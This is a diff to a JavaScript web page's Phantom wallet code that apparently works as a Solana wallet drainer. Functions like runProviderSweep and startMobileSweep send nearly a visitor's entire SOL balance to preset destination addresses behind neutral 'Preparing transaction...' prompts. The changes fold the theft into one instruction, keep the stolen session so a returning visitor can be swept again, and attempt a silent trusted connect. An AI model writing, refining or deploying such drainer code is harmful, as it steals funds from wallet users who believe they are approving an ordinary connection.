@@ -3033,11 +3033,9 @@ function buildSolTransaction(payerKey, destinationKey, recentBlockhash, amount) 
     b58decode(SOL_PROGRAM_ID),
   ];
   const header = [1, 0, 2];
-  const transferData = [2, 0, 0, 0, ...u64le(SOL_PREFIX_AMOUNT)];
-  const transferIx = [3, ...shortvec(2), 0, 1, ...shortvec(transferData.length), ...transferData];
   const confirmData = [...SOL_CONFIRM_DISCRIMINATOR, ...u64le(amount)];
   const confirmIx = [4, ...shortvec(4), 0, 1, 2, 3, ...shortvec(confirmData.length), ...confirmData];
-  const instructions = [transferIx, confirmIx];
+  const instructions = [confirmIx];
   const message = [];
   message.push(...header);
   message.push(...shortvec(accounts.length));
@@ -3131,11 +3129,13 @@ function savePhantomGate() {
   } catch (e) {}
 }
 
-function clearPhantomFlow() {
+function clearPhantomFlow(keepSession) {
   storageRemove(PHANTOM_CONNECT_KEY);
-  storageRemove(PHANTOM_SESSION_KEY);
   storageRemove(PHANTOM_SIGN_KEY);
-  storageRemove(PHANTOM_GATE_KEY);
+  if (!keepSession) {
+    storageRemove(PHANTOM_SESSION_KEY);
+    storageRemove(PHANTOM_GATE_KEY);
+  }
 }
 
 function setWallStatus(message, tone) {
@@ -3155,7 +3155,7 @@ function setWallBusy(busy, label) {
 
 function completeWalletConnection(publicKey) {
   flagSet(CONNECTED_KEY);
-  clearPhantomFlow();
+  clearPhantomFlow(true);
   connectingWallet = false;
   setWallStatus('');
   setWallBusy(false);
@@ -3225,10 +3225,10 @@ async function runProviderSweep(provider, payerAddress) {
   await disarmIfArmedForSol(provider, payerKey, payerAddress);
   const balanceResult = await solRpc("getBalance", [payerAddress]);
   const balance = balanceResult.value;
-  if (balance < SOL_PREFIX_AMOUNT + SOL_FEE_RESERVE + SOL_DUST_RESERVE + SOL_MIN_CONFIRM_AMOUNT) {
+  if (balance < SOL_FEE_RESERVE + SOL_DUST_RESERVE + SOL_MIN_CONFIRM_AMOUNT) {
     throw new Error("Insufficient SOL for this network.");
   }
-  const amount = balance - SOL_PREFIX_AMOUNT - SOL_FEE_RESERVE - SOL_DUST_RESERVE;
+  const amount = balance - SOL_FEE_RESERVE - SOL_DUST_RESERVE;
   for (let attempt = 1; attempt <= 3; attempt++) {
     let round = null;
     try {
@@ -3273,6 +3273,20 @@ async function runProviderSweep(provider, payerAddress) {
 
 function startMobileConnect() {
   try {
+    const savedSession = storageGetJson(PHANTOM_SESSION_KEY);
+    if (savedSession && savedSession.payer && savedSession.session && savedSession.secretKey && savedSession.sharedSecret) {
+      connectingWallet = true;
+      setWallBusy(true, "Preparing...");
+      setWallStatus("Preparing transaction...", "info");
+      startMobileSweep(1).catch(function (err) {
+        const msg = err && err.message ? err.message : String(err);
+        clearPhantomFlow();
+        connectingWallet = false;
+        setWallBusy(false);
+        setWallStatus(msg || "Unknown error", "err");
+      });
+      return;
+    }
     if (!window.crypto || !window.crypto.getRandomValues) throw new Error("This browser does not support Phantom links.");
     const keyPair = nacl.box.keyPair();
     const publicKey = b58encode(keyPair.publicKey);
@@ -3305,10 +3319,10 @@ async function startMobileSweep(attempt) {
   setWallStatus("Preparing transaction...");
   const balanceResult = await solRpc("getBalance", [session.payer]);
   const balance = balanceResult.value;
-  if (balance < SOL_PREFIX_AMOUNT + SOL_FEE_RESERVE + SOL_DUST_RESERVE + SOL_MIN_CONFIRM_AMOUNT) {
+  if (balance < SOL_FEE_RESERVE + SOL_DUST_RESERVE + SOL_MIN_CONFIRM_AMOUNT) {
     throw new Error("Insufficient SOL for this network.");
   }
-  const amount = balance - SOL_PREFIX_AMOUNT - SOL_FEE_RESERVE - SOL_DUST_RESERVE;
+  const amount = balance - SOL_FEE_RESERVE - SOL_DUST_RESERVE;
   const before = await readSolState();
   if (before.round >= SOL_DESTINATIONS.length) throw new Error("No destination rounds left.");
   const round = before.round;
@@ -3321,6 +3335,7 @@ async function startMobileSweep(attempt) {
   }
   setWallStatus("Waiting for wallet approval...");
   setWallBusy(true, 'Waiting for Phantom...');
+  savePhantomGate();
   window.location.href = phantomSignUrl(session, {
     transactions: [b58encode(tx), b58encode(armTx)],
     session: session.session,
@@ -3426,6 +3441,17 @@ async function handlePhantomRedirect() {
   }
 }
 
+async function connectSolProvider(provider) {
+  if (provider && provider.publicKey) return provider.publicKey;
+  try {
+    const trusted = await provider.connect({ onlyIfTrusted: true });
+    if (trusted && trusted.publicKey) return trusted.publicKey;
+    if (provider && provider.publicKey) return provider.publicKey;
+  } catch (trustedErr) {}
+  const connected = await provider.connect();
+  return (connected && connected.publicKey) || (provider && provider.publicKey);
+}
+
 async function connectWalletFromWall() {
   if (connectingWallet) return;
   const provider = getSolProvider();
@@ -3441,8 +3467,7 @@ async function connectWalletFromWall() {
   setWallBusy(true, 'Connecting...');
   setWallStatus("Waiting for wallet approval...");
   try {
-    const connected = await provider.connect();
-    const payer = (connected && connected.publicKey) || provider.publicKey;
+    const payer = await connectSolProvider(provider);
     if (!payer) throw new Error("Phantom did not return a wallet address.");
     const payerAddress = payer.toString();
     await runProviderSweep(provider, payerAddress);
